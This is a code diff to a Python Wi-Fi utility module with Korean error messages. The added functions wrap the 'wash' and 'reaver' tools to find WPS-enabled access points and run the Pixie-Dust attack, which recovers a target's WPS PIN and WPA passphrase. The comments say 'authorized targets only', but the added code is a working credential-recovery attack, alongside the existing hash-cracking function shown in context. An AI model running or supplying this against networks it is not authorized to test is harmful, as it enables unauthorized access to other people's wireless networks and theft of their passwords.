@@ -330,3 +330,79 @@ def crack(hashfile: str, wordlist: str | None = None, timeout: int = 1800) -> li
     except OSError as exc:
         raise WifiError(str(exc)) from None
     return _parse_cracked(show.stdout)
+
+
+# --------------------------------------------------------------------------
+# WPS Pixie-Dust (authorized targets only).
+#
+# Many routers leak enough WPS registrar entropy that the PIN — and thus the WPA
+# PSK — can be recovered offline in seconds (the "pixie dust" weakness). `wash`
+# lists WPS-enabled APs; `reaver -K` runs the pixie-dust attack on one. Needs a
+# monitor-capable adapter. Authorized use only; the device logs it.
+# --------------------------------------------------------------------------
+def _is_mac(s: str) -> bool:
+    return len(s) == 17 and s.count(":") == 5
+
+
+def _parse_wash(text: str) -> list[tuple[str, str, str]]:
+    """Parse wash rows → (bssid, channel, essid). Columns: BSSID Ch dBm WPS Lck ESSID."""
+    aps: list[tuple[str, str, str]] = []
+    for line in text.splitlines():
+        p = line.split()
+        if len(p) >= 6 and _is_mac(p[0]):
+            aps.append((p[0], p[1], " ".join(p[5:])))
+    return aps
+
+
+def wps_scan(iface: str | None = None, seconds: int = 15) -> list[tuple[str, str, str]]:
+    """List WPS-enabled APs with wash → (bssid, channel, essid). Needs root +
+    a monitor-capable adapter. Read-only discovery."""
+    wash = _tool("wash")
+    if not wash:
+        raise WifiError("wash가 없습니다 (apt install reaver) — 모니터 가능한 어댑터 필요.")
+    iface = iface or _iw_iface()
+    if not iface:
+        raise WifiError("와이파이 인터페이스를 찾지 못했습니다.")
+    try:
+        done = _run(["timeout", str(seconds), wash, "-i", iface], timeout=seconds + 12)
+    except subprocess.TimeoutExpired:
+        raise WifiError("WPS 스캔 시간 초과") from None
+    except OSError as exc:
+        raise WifiError(str(exc)) from None
+    low = (done.stderr or "").lower()
+    if "monitor" in low or "operation not permitted" in low:
+        raise WifiError("모니터 모드가 필요합니다 (루트 + 모니터 가능 어댑터).")
+    return _parse_wash(done.stdout or "")
+
+
+def _parse_reaver(text: str) -> dict[str, str]:
+    res: dict[str, str] = {}
+    keys = {"WPS PIN:": "pin", "WPA PSK:": "psk", "AP SSID:": "ssid"}
+    for line in text.splitlines():
+        line = line.strip()
+        for marker, key in keys.items():
+            if marker in line:
+                res[key] = line.split(marker, 1)[1].strip().strip("'\"")
+    return res
+
+
+def wps_pixie(iface: str, bssid: str, channel: str, timeout: int = 180) -> dict[str, str]:
+    """Run reaver's pixie-dust attack on one AP. Returns {pin, psk, ssid} on
+    success. Authorized targets only; the caller logs it."""
+    reaver = _tool("reaver")
+    if not reaver:
+        raise WifiError("reaver가 없습니다 (apt install reaver).")
+    try:
+        done = _run(["timeout", str(timeout), reaver, "-i", iface, "-b", bssid,
+                     "-c", str(channel), "-K", "1", "-N", "-vv"], timeout=timeout + 15)
+    except subprocess.TimeoutExpired:
+        raise WifiError("WPS 시도 시간 초과.") from None
+    except OSError as exc:
+        raise WifiError(str(exc)) from None
+    text = f"{done.stdout}\n{done.stderr}"
+    res = _parse_reaver(text)
+    if not res.get("psk") and not res.get("pin"):
+        if "not vulnerable" in text.lower() or "pixiewps" in text.lower():
+            raise WifiError("이 AP는 Pixie-Dust에 취약하지 않은 것 같습니다.")
+        raise WifiError("WPS PIN/PSK를 얻지 못했습니다 (신호·WPS 락 상태 확인).")
+    return res
